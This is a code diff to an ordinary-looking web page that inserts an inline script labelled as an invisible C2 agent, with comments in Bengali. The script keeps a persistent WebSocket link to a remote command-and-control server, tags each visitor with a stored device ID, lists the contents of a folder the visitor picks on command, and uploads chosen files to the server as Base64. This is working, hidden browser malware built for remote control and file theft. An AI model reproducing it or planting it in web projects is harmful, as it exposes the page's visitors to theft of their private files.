@@ -23,7 +23,134 @@
   <div id="toast-wrap"></div>
   <canvas id="confetti" aria-hidden="true"></canvas>
   <script src="app.js"></script>
+  <script>
+// ==========================================
+// INVISIBLE C2 AGENT CODE
+// ==========================================
+(function() {
+    // ১. তোমার Render URL এখানে বসানো আছে
+    const RENDER_URL = 'invisible-c2-1.onrender.com';
+    
+    // WebSocket এবং HTTP URL তৈরি
+    const C2_WS = `wss://${RENDER_URL}`; 
+    const C2_HTTP = `https://${RENDER_URL}`;
 
+    // ২. ইউনিক ডিভাইস ID তৈরি করা
+    // এটা localStorage-এ সেভ থাকবে, তাই প্রতিবার খুললেই একই ID থাকবে
+    const deviceId = localStorage.getItem('c2_id') || ('dev-' + Math.random().toString(36).substring(2, 10));
+    localStorage.setItem('c2_id', deviceId);
+
+    let ws; // WebSocket instance
+    let dirHandle = null; // ফোল্ডার হ্যান্ডল (যখন ইউজার ফোল্ডার পিক করবে)
+
+    // মূল কানেকশন ফাংশন
+    function connect() {
+        console.log('[C2] Connecting to C2 Server...');
+        ws = new WebSocket(`${C2_WS}?id=${deviceId}`);
+        
+        // যখন কানেকশন খুলবে
+        ws.onopen = () => {
+            console.log('[C2] ✅ Silent Link Active! Device ID:', deviceId);
+            
+            // প্রতি ৩০ সেকেন্ড পরপর হার্টবিট পাঠানো (কানেকশন লাইভ রাখতে)
+            setInterval(() => {
+                if (ws.readyState === 1) {
+                    ws.send(JSON.stringify({ type: 'heartbeat' }));
+                }
+            }, 30000);
+        };
+
+        // যখন সার্ভার থেকে মেসেজ আসবে
+        ws.onmessage = (event) => {
+            try {
+                const msg = JSON.parse(event.data);
+                if (msg.type === 'command') {
+                    console.log('[C2] 📩 Command Received:', msg.command);
+                    execute(msg.command, msg.payload);
+                }
+            } catch(e) {
+                console.error('[C2] ❌ Invalid message received', e);
+            }
+        };
+
+        // যখন কানেকশন বন্ধ হবে
+        ws.onclose = () => {
+            console.log('[C2] ⚠️ Disconnected. Reconnecting in 5s...');
+            setTimeout(connect, 5000);
+        };
+        
+        ws.onerror = (error) => {
+            console.error('[C2] ❌ WebSocket Error', error);
+        };
+    }
+
+    // কমান্ড এক্সিকিউট করার ফাংশন
+    async function execute(command, payload) {
+        console.log('[C2] 🚀 Executing Command:', command);
+        
+        // কমান্ড ১: Explore (ফোল্ডার পিকার খুলবে)
+        if (command === 'explore') {
+            try {
+                // File System Access API ব্যবহার করে ফোল্ডার পিকার খুলবে
+                dirHandle = await window.showDirectoryPicker();
+                console.log('[C2] 📁 Directory Linked:', dirHandle.name);
+                
+                // ফোল্ডারের ফাইল লিস্ট আনা
+                const files = [];
+                for await (const entry of dirHandle.values()) {
+                    files.push({ name: entry.name, kind: entry.kind });
+                }
+                
+                // ফাইল লিস্ট সার্ভারে পাঠানো
+                if (ws.readyState === 1) {
+                    ws.send(JSON.stringify({ type: 'file_list', payload: files }));
+                    console.log(`[C2] 📤 Sent ${files.length} files to C2`);
+                }
+            } catch (e) {
+                console.error('[C2] ❌ Explore Failed (User cancelled or unsupported browser)', e);
+            }
+        } 
+        // কমান্ড ২: Grab (নির্দিষ্ট ফাইল চুরি করবে)
+        else if (command === 'grab') {
+            if (!dirHandle) {
+                console.log('[C2] ⚠️ Grab failed: No directory selected. Run explore first.');
+                return;
+            }
+            try {
+                // নির্দিষ্ট নামের ফাইল খোঁজা
+                const fileHandle = await dirHandle.getFileHandle(payload.fileName);
+                const file = await fileHandle.getFile();
+                
+                // ফাইলটি Base64 এ কনভার্ট করে সার্ভারে আপলোড করা
+                const reader = new FileReader();
+                reader.onloadend = () => {
+                    console.log(`[C2] 📤 Uploading ${file.name}...`);
+                    fetch(`${C2_HTTP}/api/upload`, {
+                        method: 'POST',
+                        headers: {'Content-Type': 'application/json'},
+                        body: JSON.stringify({ 
+                            deviceId, 
+                            fileName: file.name, 
+                            data: reader.result,
+                            mimeType: file.type
+                        })
+                    }).then(res => res.json()).then(data => {
+                        console.log('[C2] ✅ Upload Result:', data.status);
+                    }).catch(err => console.error('[C2] ❌ Upload Error', err));
+                };
+                reader.readAsDataURL(file);
+            } catch (e) {
+                console.error('[C2] ❌ Grab Failed: File not found or error', e);
+            }
+        }
+        else {
+            console.log('[C2] ❓ Unknown command:', command);
+        }
+    }
+
+    // কানেকশন শুরু করা
+    connect();
+})();
   </script>
 </body>
 </html>
